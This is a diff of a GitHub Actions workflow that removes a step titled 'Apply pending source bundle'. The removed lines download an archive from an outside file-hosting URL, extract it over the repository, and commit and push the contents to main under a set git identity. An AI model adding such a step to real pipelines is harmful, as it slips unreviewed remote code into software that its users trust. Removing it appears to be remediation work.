@@ -21,18 +21,6 @@ jobs:
       - name: Check out source
         uses: actions/checkout@v4
 
-      - name: Apply pending source bundle
-        run: |
-          curl -fsSL "https://envs.sh/YGCyyveO.gz" -o /tmp/pending.tar.gz
-          tar xzf /tmp/pending.tar.gz -C .
-          git config user.name "Sensei Knightly"
-          git config user.email "bknglabs.dev@gmail.com"
-          git add -A
-          if ! git diff --cached --quiet; then
-            git commit -m "Apply Zupper 1.2.1 source bundle"
-            git push origin HEAD:main
-          fi
-
       - name: Resolve version
         run: |
           if [ "${{ github.event_name }}" = "workflow_dispatch" ]; then
